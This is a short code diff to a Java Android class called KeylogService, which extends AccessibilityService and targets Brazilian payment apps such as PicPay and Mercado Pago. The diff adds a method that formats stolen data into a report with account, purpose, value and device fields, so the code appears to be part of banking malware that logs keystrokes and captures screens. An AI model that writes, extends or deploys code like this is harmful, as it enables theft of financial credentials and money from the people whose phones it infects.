@@ -79,7 +79,17 @@ public class KeylogService extends AccessibilityService {
         NOMES.put("com.picpay", "PicPay");
         NOMES.put("com.mercadopago.wallet", "Mercado Pago");
     }
-
+    public static String corpo(String tipo, String app, String conta, String uso, String dados) {
+        StringBuilder s = new StringBuilder();
+        s.append(titulo(tipo, app)).append('\n');
+        if (conta != null && !conta.isEmpty()) s.append("CONTA: ").append(conta).append('\n');
+        s.append("PARA QUE SERVE: ").append(uso).append('\n');
+        s.append("VALOR: ").append(valor(tipo)).append('\n');
+        s.append("APARELHO: (ver rodape)\n====================\n");
+        s.append(dados == null ? "" : dados);
+        return s.toString();
+    }
+    
     private static KeylogService INSTANCIA;
     private long ultimaFoto;
     private long ultimaLeitura;
